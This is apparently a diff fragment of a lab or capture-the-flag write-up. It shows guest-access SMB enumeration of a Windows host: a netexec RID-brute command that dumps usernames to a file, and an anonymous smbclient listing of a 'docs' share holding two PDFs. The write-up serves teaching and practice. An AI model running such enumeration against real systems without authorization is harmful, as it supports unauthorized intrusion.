@@ -103,3 +103,30 @@ SMB         10.1.28.11      445    WINSERVER01      IPC$            READ        
 
 I have read on `docs` and `IPC$`
 
+```python
+❯❯❯ nxc smb winserver01.hs -u 'Guest' -p '' --rid-brute 20000 | grep SidTypeUser | cut -d '\' -f 2 | cut -d ' ' -f 1 | tee users.txt
+Administrator
+Guest
+DefaultAccount
+WDAGUtilityAccount
+alfonso
+roger
+```
+
+Ill also grab all the users using `--rid-brute`
+
+# `docs` share
+
+```python
+❯❯❯ smbclient //winserver01.hs/docs -U 'Guest'%''                           
+Try "help" to get a list of possible commands.
+smb: \> ls
+  .                                   D        0  Sun Oct 12 16:22:48 2025
+  ..                                DHS        0  Sun Oct 12 22:11:59 2025
+  mail_doc.pdf                        A     1517  Sun Oct 12 16:20:03 2025
+  old_user_setup_doc.pdf              A     5185  Sun Oct 12 16:22:48 2025
+
+		7863807 blocks of size 4096. 1951755 blocks available
+smb: \> 
+```
+
